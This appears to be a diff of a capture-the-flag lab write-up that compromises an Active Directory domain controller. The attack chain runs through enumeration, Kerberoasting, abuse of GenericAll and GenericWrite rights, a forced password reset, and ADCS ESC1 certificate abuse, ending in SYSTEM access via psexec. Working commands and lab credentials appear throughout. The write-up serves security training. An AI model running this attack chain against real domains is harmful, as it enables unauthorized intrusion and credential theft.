@@ -6,13 +6,17 @@
 
 ---
 
-# Port enumeration
+### Port enumeration
+
 Rustscan:
+
 ```bash
 rustscan -a 10.1.142.84 -g -- -Pn
 10.1.142.84 -> [53,88,135,139,389,464,445,593,636,3268,3269,3389,5985,9389,49282,49669,49664,64808,64821,64835,64809,64853]
 ```
+
 Nmap:
+
 ```shell
 sudo nmap -sTCV -Pn -open -T4 10.1.142.84 -p 53,88,135,139,389,464,445,593,636,3268,3269,3389,5985,9389,49282,49669,49664,64808,64821,64835,64809,64853                                                                            
 Starting Nmap 7.99 ( https://nmap.org ) at 2026-07-23 16:31 -0400
@@ -85,48 +89,62 @@ Host script results:
 |_    Message signing enabled and required
 ```
 
-# SMB enumeration
+### SMB enumeration
 
 No internsting share.
+
 ![[Pasted image 20260723165108.png]]
 
 but we can enumerate domain users and their description, from which i created a list of users.
+
 ```bash
 netexec smb 10.1.142.84 -u 'faraday' -p 'hacksmarter123' --users
 ```
+
 ![[Pasted image 20260723165356.png]]
 
-# Bloodhound
+### Bloodhound
+
 using Netexec with provided credentials to generate bloodhound files.
+
 ```
 netexec ldap 10.1.142.84 -u 'faraday' -p 'hacksmarter123' --bloodhound -c All --dns-server 10.1.142.84
 ```
 
 Found a kerberoastable user "alt.svc" who have a GenericAll control over "yorinobu".
+
 ![[Pasted image 20260723164808.png]]
+
 ![[Pasted image 20260723165004.png]]
 
 And "yorinobu" have GenericWrite control over "soulkiller.svc".
+
 ![[Pasted image 20260723165615.png]]
+
 But nothing interesting for "soulkiller.svc" user.
 
-# Kerberoasting
+### Kerberoasting
 
 Using GetUsersSPNs.py, we're able to get a Kerberos hash for the user "alt.svc"
+
 ![[Pasted image 20260724102502.png]]
 
 and cracking it with Hashcat is a success.
+
 ```bash
 hashcat -a 0 kerberoast.hash ~/tools/wordlist/rockyouAH9BF3.txt 
 ```
+
 ![[Pasted image 20260724102643.png]]
 
 Credential are well valid.
+
 ![[Pasted image 20260724103050.png]]
 
-# Abusing GenericAll
+### Abusing GenericAll
 
 Abusing GenericAll of "alt.svc" over "yorinobu" using Targetedkerberoast.py.
+
 ![[Pasted image 20260724103326.png]]
 
 ```bash
@@ -134,12 +152,15 @@ targetedKerberoast.py -v -d hacksmarter.local -u alt.svc -p <password>
 ```
 
 And we got a hash for "yorinobu"
+
 ![[Pasted image 20260724103836.png]]
 
 but Hashcat didn't succeed.
+
 ![[Pasted image 20260724104210.png]]
 
 So let's try to change the password instead.
+
 ![[Pasted image 20260724104303.png]]
 
 ```bash
@@ -147,58 +168,74 @@ net rpc password "Yorinobu" 'Passw0rd!' -U "hacksmarter.local"/"alt.svc"%"<passw
 ```
 
 no error, and it is validated with Netexec.
+
 ![[Pasted image 20260724104744.png]]
 
-# Abusing GenericWrite
+### Abusing GenericWrite
 
 Now lets move to "soulkiller.src" abusing "yorinobu" GenericWrite over it.
+
 ![[Pasted image 20260724104951.png]]
 
 lets use again Targetedkerberoast.py.
+
 ```bash
 targetedKerberoast.py -v -d hacksmarter.local -u Yorinobu -p 'Passw0rd!'
 ```
 
 And we've got the hash
+
 ![[Pasted image 20260724105322.png]]
 
 Hashcat was a success this time
+
 ![[Pasted image 20260724105429.png]]
 
 Credential are valid.
+
 ![[Pasted image 20260724105616.png]]
 
 I started thinking that I'm on a rabbit hole trail since the begging but then, i remembered the description of this last compromised user (that why taking notes is importing) :
+
 ![[Pasted image 20260724110501.png]]
-# ADCS Abuse
+
+### ADCS Abuse
 
 Using Certify in order to enumerate CA  on this DC and any vulnerable template.
+
 ```bash
 certipy-ad find -u 'Soulkiller.svc@hacksmarter.local' -p '<password>' -dc-ip 10.1.142.84 -enabled -vulnerable
 ```
+
 ![[Pasted image 20260724110922.png]]
 
 And we have an ESC1 vulnerability on a template which can grant as a certificate to impersonate a domain admin since "soulkiller.svc" can enroll it.
+
 ![[Pasted image 20260724111006.png]]
 
 Next we need to request a certificate with a domain admin UPN (or SID).
 We can see in bloodhound result the user "the_emperor" as a domain admin, which I will be targeting.
+
 ![[Pasted image 20260724112511.png]]
 
 Success! now, let's authenticate using created PFX file. And we've got, his highness, "the_emperor" hash.
+
 ![[Pasted image 20260724112715.png]]
 
 And finally, connecting using Psexecsvc.py and WE ARE "NT AUTHORITY\SYSTEM"!!!
 *note : impacket-psexec did fail to launch, that why Im using an alternative* 
+
 ![[Pasted image 20260724112332.png]]
 
 I will lets guess where the root.txt will be availble
 
+---
 
 Happy Hunting!
 
 ---
 *reference and tools:*
+
 https://ring0shady.github.io/posts/adcs-complete-attack-guide/#esc1--enrollee-supplies-subject--client-authentication
 https://orange-cyberdefense.github.io/ocd-mindmaps/img/mindmap_ad_dark_classic_2025.03.excalidraw.svg
 https://github.com/sensepost/susinternals/blob/main/psexecsvc.py
